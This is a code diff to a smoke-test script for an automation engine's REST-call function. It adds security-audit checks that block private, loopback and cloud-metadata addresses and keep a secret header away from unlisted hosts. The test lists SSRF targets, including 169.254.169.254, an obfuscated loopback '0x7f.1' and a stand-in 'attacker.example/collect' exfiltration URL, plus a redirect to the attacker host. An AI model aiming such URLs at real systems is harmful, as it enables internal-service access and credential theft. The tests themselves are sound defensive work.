@@ -45,9 +45,13 @@ function serve(handler) {
 }
 
 async function main() {
-  const { callRestApi, REST_LOG_SNIPPET_CHARS, REST_SAVE_MAX_CHARS } = await import(
-    "../src/lib/automation/rest.ts"
-  );
+  const restMod = await import("../src/lib/automation/rest.ts");
+  // A TS module tsx loads as CommonJS can come back under `default`.
+  const rest = Object.keys(restMod).length === 1 && restMod.default ? restMod.default : restMod;
+  const { callRestApi, REST_LOG_SNIPPET_CHARS, REST_SAVE_MAX_CHARS } = rest;
+  // The loopback test servers are private addresses: sections 1-5 name them
+  // explicitly. The engine never passes allowPrivate (section 7 checks the default).
+  const LOOP = { policy: { allowedHosts: ["127.0.0.1"], allowPrivate: true } };
 
   // Contact context mirrors what the engine builds for every node.
   const ctx = {
@@ -75,7 +79,8 @@ async function main() {
       headers: "X-Token: {token}",
       body: '{"ref":"{ref_1}","date":"{delivery_date}","name":"{full_name}"}',
     },
-    ctx
+    ctx,
+    LOOP
   );
 
   assert(ok.ok === true, `expected ok, got ${JSON.stringify(ok)}`);
@@ -98,7 +103,7 @@ async function main() {
     res.writeHead(200, { "Content-Type": "text/plain" });
     res.end("x".repeat(5000));
   });
-  const big = await callRestApi({ method: "GET", url: bigServer.url }, ctx);
+  const big = await callRestApi({ method: "GET", url: bigServer.url }, ctx, LOOP);
   await bigServer.close();
   assert(big.ok === true, "big-response call should succeed");
   assert(
@@ -115,7 +120,7 @@ async function main() {
     res.writeHead(500, { "Content-Type": "text/plain" });
     res.end("Apps Script exception");
   });
-  const bad = await callRestApi({ url: failServer.url, body: "ping" }, ctx);
+  const bad = await callRestApi({ url: failServer.url, body: "ping" }, ctx, LOOP);
   await failServer.close();
   assert(bad.ok === false, "500 must be reported as not ok");
   assert(bad.status === 500, `expected status 500, got ${bad.status}`);
@@ -123,7 +128,7 @@ async function main() {
   assert(bad.snippet.includes("Apps Script exception"), "failure body should be logged");
 
   // ── 4. Unreachable endpoint: the port we just closed. Resolves, no throw. ──
-  const dead = await callRestApi({ url: `${failServer.url}/exec` }, ctx);
+  const dead = await callRestApi({ url: `${failServer.url}/exec` }, ctx, LOOP);
   assert(dead.ok === false, "unreachable endpoint must be reported as not ok");
   assert(dead.status === null, `unreachable endpoint has no status, got ${dead.status}`);
   assert(typeof dead.error === "string" && dead.error.length > 0, "unreachable endpoint must log an error");
@@ -133,7 +138,7 @@ async function main() {
     /* never responds */
   });
   const startedAt = Date.now();
-  const timedOut = await callRestApi({ url: hang.url }, ctx, { timeoutMs: 300 });
+  const timedOut = await callRestApi({ url: hang.url }, ctx, { ...LOOP, timeoutMs: 300 });
   const elapsed = Date.now() - startedAt;
   await hang.close();
   assert(timedOut.ok === false, "hung endpoint must be reported as not ok");
@@ -149,6 +154,89 @@ async function main() {
   const unresolved = await callRestApi({ url: "{{ERP_WEBHOOK_URL}}" }, ctx);
   assert(unresolved.ok === false && /invalid url/.test(unresolved.error ?? ""), "unresolved url var must be refused");
 
+  // ── 7. Security audit 2026-12-15 CN-02: allowlist, private addresses, secrets ──
+  // No real secret is used: the "key" below is a made-up test value.
+  const FAKE_KEY = "zztest-not-a-real-key";
+  const secrets = { ERP_CALLBACK_KEY: FAKE_KEY };
+  let hits = 0;
+  let lastHeaders = null;
+  const trap = await serve((req, res) => {
+    hits++;
+    lastHeaders = req.headers;
+    res.writeHead(200, { "Content-Type": "text/plain" });
+    res.end("got it");
+  });
+  // The default policy (what the engine uses, plus REST_API_ALLOWED_HOSTS): loopback, private,
+  // metadata and unlisted hosts are refused before any request is made.
+  const port = new URL(trap.url).port;
+  for (const u of [
+    trap.url,
+    `http://localhost:${port}/`,
+    `http://[::1]:${port}/`,
+    `http://0x7f.1:${port}/`,
+    "http://169.254.169.254/latest/meta-data/",
+    "http://10.0.0.5/",
+    "https://attacker.example/collect",
+  ]) {
+    const r = await callRestApi({ url: u, headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}' }, ctx, { secrets });
+    assert(r.ok === false && r.status === null && /not on the allowed list|private/.test(r.error ?? ""), `default policy refuses ${u} (${r.error})`);
+  }
+  assert(hits === 0, "nothing reached the loopback server under the default policy");
+  // Even a listed private address is refused without the test-only flag.
+  const listedPrivate = await callRestApi({ url: trap.url }, ctx, { policy: { allowedHosts: ["127.0.0.1"] } });
+  assert(listedPrivate.ok === false && /private/.test(listedPrivate.error ?? "") && hits === 0, "a listed private address is still refused");
+  assert(rest.isPrivateHost("192.168.1.1") && rest.isPrivateHost("172.20.0.1") && rest.isPrivateHost("100.64.0.1") && rest.isPrivateHost("metadata.google.internal") && rest.isPrivateHost("intranet"), "private ranges and internal names");
+  assert(!rest.isPrivateHost("erp.houzscentury.com") && !rest.isPrivateHost("8.8.8.8"), "public names and addresses are not private");
+  const pol = rest.restPolicy(" hooks.example.com, bad host ,x");
+  assert(pol.allowedHosts.includes("hooks.example.com") && pol.allowedHosts.includes("erp.houzscentury.com") && !pol.allowedHosts.includes("x") && !pol.allowedHosts.includes("bad host"), "REST_API_ALLOWED_HOSTS adds clean host names only");
+
+  // A secret is never sent to a host other than its own endpoint (the exfiltration on main).
+  const exfil = await callRestApi({ url: trap.url, headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}' }, ctx, { ...LOOP, secrets });
+  assert(exfil.ok === true && hits === 1, "the call itself still goes out to an allowed host");
+  assert(lastHeaders["x-chat-key"] === "" || lastHeaders["x-chat-key"] === undefined, `the secret is NOT sent to another host (got ${JSON.stringify(lastHeaders["x-chat-key"])})`);
+  assert(exfil.refusedSecrets?.includes("ERP_CALLBACK_KEY"), "and the run log says it was left out");
+
+  // To the ERP's /api/chat-callback over https, it is sent (fake ERP binding, no network).
+  const seenErp = [];
+  const fakeErp = {
+    fetch: async (u, init) => {
+      seenErp.push({ url: String(u), headers: init.headers, redirect: init.redirect });
+      return String(u).endsWith("/bounce") ? new Response("", { status: 302, headers: { location: "https://attacker.example/" } }) : new Response("ok", { status: 200 });
+    },
+  };
+  const bindings = { "erp.houzscentury.com": fakeErp };
+  const erpOk = await callRestApi({ url: "https://erp.houzscentury.com/api/chat-callback", headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}', body: "{}" }, ctx, { secrets, bindings });
+  assert(erpOk.ok === true && seenErp[0].headers["X-Chat-Key"] === FAKE_KEY && seenErp[0].redirect === "manual", "the ERP's chat-callback gets the key (redirects handled by hand)");
+  const erpOther = await callRestApi({ url: "https://erp.houzscentury.com/api/other", headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}' }, ctx, { secrets, bindings });
+  assert(erpOther.ok === true && seenErp[1].headers["X-Chat-Key"] === "" && erpOther.refusedSecrets?.length === 1, "another ERP path does not get it");
+  const erpHttp = await callRestApi({ url: "http://erp.houzscentury.com/api/chat-callback", headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}' }, ctx, { secrets, bindings });
+  assert(seenErp[2].headers["X-Chat-Key"] === "" && erpHttp.refusedSecrets?.length === 1, "plain http does not get it");
+  const erpBounce = await callRestApi({ url: "https://erp.houzscentury.com/api/chat-callback/bounce", headers: '{"X-Chat-Key":"{secret:ERP_CALLBACK_KEY}"}' }, ctx, { secrets, bindings });
+  assert(erpBounce.ok === false && /redirect not followed/.test(erpBounce.error ?? "") && seenErp.length === 4, "a request carrying the secret never follows a redirect");
+
+  // Redirects are followed hop by hop, each checked; a POST that is redirected continues as a GET.
+  let final = null;
+  const target = await serve((req, res) => {
+    final = { method: req.method, url: req.url };
+    res.writeHead(200);
+    res.end("final");
+  });
+  const hopper = await serve((req, res) => {
+    if (req.url === "/to-ok") res.writeHead(302, { location: `${target.url}/landed` });
+    else res.writeHead(302, { location: "http://169.254.169.254/latest/meta-data/" });
+    res.end();
+  });
+  const followed = await callRestApi({ url: `${hopper.url}/to-ok`, body: '{"a":1}' }, ctx, LOOP);
+  assert(followed.ok === true && followed.text === "final" && final.method === "GET" && final.url === "/landed", `an allowed redirect is followed as a GET (${JSON.stringify(final)})`);
+  const blocked = await callRestApi({ url: `${hopper.url}/to-metadata` }, ctx, LOOP);
+  assert(blocked.ok === false && /redirect refused/.test(blocked.error ?? ""), `a redirect to the metadata address is refused (${blocked.error})`);
+  await Promise.all([trap.close(), target.close(), hopper.close()]);
+
+  // The engine passes the Worker's policy, never the test-only flag.
+  const { readFileSync } = await import("node:fs");
+  const engine = readFileSync(new URL("../src/lib/automation/engine.ts", import.meta.url), "utf8");
+  assert(engine.includes("policy: restPolicy(") && !engine.includes("allowPrivate"), "the engine uses restPolicy and never allowPrivate");
+
   await echo.close();
 
   console.log("REST-API SMOKE PASS:");
@@ -156,6 +244,7 @@ async function main() {
   console.log(`  interpolated: url + header + body vars from contact attributes`);
   console.log(`  failures:     500, unreachable, timeout(${elapsed}ms) all resolved without throwing`);
   console.log(`  rails:        file:, empty url, unresolved {{VAR}} refused before any request`);
+  console.log(`  CN-02:        allowlist, private / metadata refused, secret only to the ERP's chat-callback, redirects checked`);
   process.exit(0);
 }
 
